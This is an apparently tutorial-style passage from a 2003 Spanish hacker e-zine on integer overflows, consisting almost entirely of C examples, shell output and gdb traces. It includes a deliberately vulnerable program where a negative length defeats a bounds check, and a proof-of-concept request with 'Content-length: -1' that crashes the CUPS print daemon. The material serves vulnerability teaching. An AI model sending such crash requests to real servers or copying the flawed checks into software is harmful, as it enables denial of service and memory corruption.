@@ -1,0 +1,135 @@
+JOURNAL: 7A69
+TITULO: 7A69 Issue 15 - Integer Overflow • Neperos
+URL: https://www.neperos.com/article/ry38mbe9f28bdf17
+AUTOR: eZine
+PUBLICADO: 
+
+==============================================================================
+|-----------------------------------------------------------------------------|
+  [ 7a69#15 ]                                                  [ 23-11-2003 ]
+ \                                                                           /
+  \-------------------------------------------------------------------------/
+   { 13 - Integer Overflow.                                    }{ Runlevel }
+   |-----------------------------------------------------------------------|
+/* Ejemplo 1 */
+
+int main(){
+    int a;
+
+    a= 0;
+    printf("a =0: 0x%0.8x\n",a);
+    a+=1;
+    printf("a+=1: 0x%0.8x\n",a);
+    a-=2;
+    printf("a-=2: 0x%0.8x\n",a);
+    a=2147483647; // 2^32/2-1 Rango: -2^n a 2^n-1
+    printf("Decimal: %d ",a);
+    printf("Hexadecimal: 0x%0.8x\n",a);
+    a++;
+    printf("Decimal: %d ",a);
+    printf("Hexadecimal: 0x%0.8x\n",a);
+}
+
+runlevel@debian:/integer$ ./ejemplo1
+a =0: 0x00000000
+a+=1: 0x00000001
+a-=2: 0xffffffff
+Decimal: 2147483647 Hexadecimal: 0x7fffffff
+Decimal: -2147483648 Hexadecimal: 0x80000000
+                       < se resta --- se suma >
+
+      --> -2147483648 ... -3 -2 -1 0 1 2 3 .... 2147483647 >--
+     |                                                        |
+      -----<-------<-------<----<-----<--------<-------<------
+/* Ejemplo 2 */
+
+int main(){
+    short a;
+    unsigned short b;
+
+    a=-1;
+    b=a;
+    printf("%u | %x",b,b);
+    printf("%d | %x",a,a);
+}
+
+runlevel@debian:/integer$ ./ejemplo2
+Short con signo: -1 | Hexa: ffffffff
+Short sin signo: 65535 | Hexa: ffff
+/* Ejemplo 3 */
+
+#include <string.h>
+int main(int argc,char *argv[]){
+    short a;
+    short b;
+    char buff1[240]="AIEEE!!";
+    if(argc < 4) return -1;
+    a=atoi(argv[1]);
+    b=atoi(argv[2]);
+    if(a+b>240){
+	printf("No no!\n");
+	return -1;
+    }
+    printf("b = %u\n",(unsigned int)b);
+    printf("Buffer 1: %s\n",buff1);
+    strncpy(buff1,argv[3],b);
+    printf("Buffer 1: %s\n",buff1);
+}
+-----------------
+
+runlevel@debian:/integer$ ./ejemplo3 230 -4 AAAA
+b = 4294967292
+Buffer 1: AIEEE!!
+Segmentation fault
+#0  0x40093803 in strncpy () from /lib/libc.so.6
+(gdb) x/i 0x40093803
+0x40093803 <strncpy+163>:	movb   $0x0,(%ecx)
+(gdb) info regis ecx
+ecx            0xc0000000	-1073741824
+.............
+
+int					/* O - Number of bytes read */
+httpRead(http_t *http,			/* I - HTTP data */
+         char   *buffer,		/* I - Buffer for data */
+	 int    length)			/* I - Maximum number of bytes */
+    bytes = length;
+----
+----
+    DEBUG_printf(("httpRead: grabbing %d bytes from input buffer...\n", bytes));
+
+    memcpy(buffer, http->buffer, length);
+    http->used -= length;
+.............
+debian:~# cupsd
+debian:~# netstat -an |grep 631
+tcp        0      0 0.0.0.0:631             0.0.0.0:*               LISTEN
+debian:~# telnet localhost 631
+Trying 127.0.0.1...
+Connected to localhost.
+Escape character is '^]'.
+POST /printers HTTP/1.1
+Host: localhost
+Authorization: Basic AAA
+Content-length: -1
+
+Connection closed by foreign host.
+debian:~# telnet localhost 631
+Trying 127.0.0.1...
+telnet: Unable to connect to remote host: Connection refused
+(gdb) run -f
+Starting program: /usr/sbin/cupsd -f
+(no debugging symbols found)...
+Program received signal SIGSEGV, Segmentation fault.
+0x401031b7 in memcpy () from /lib/libc.so.6
+(gdb) info register eax
+eax            0xffffffff	-1
+(gdb)
+  var                  = form_vars + form_count;
+  var->name            = strdup(name);
+  var->nvalues         = element + 1;
+  var->avalues         = element + 1;
+  var->values          = calloc(element + 1, sizeof(char *));
+  syslog(LOG_EMERG, "Element: %d Value: %s",element,value);
+  sleep(50);
+  var->values[element] = strdup(value); <----- Aqui lo vemos
+  form_count ++;
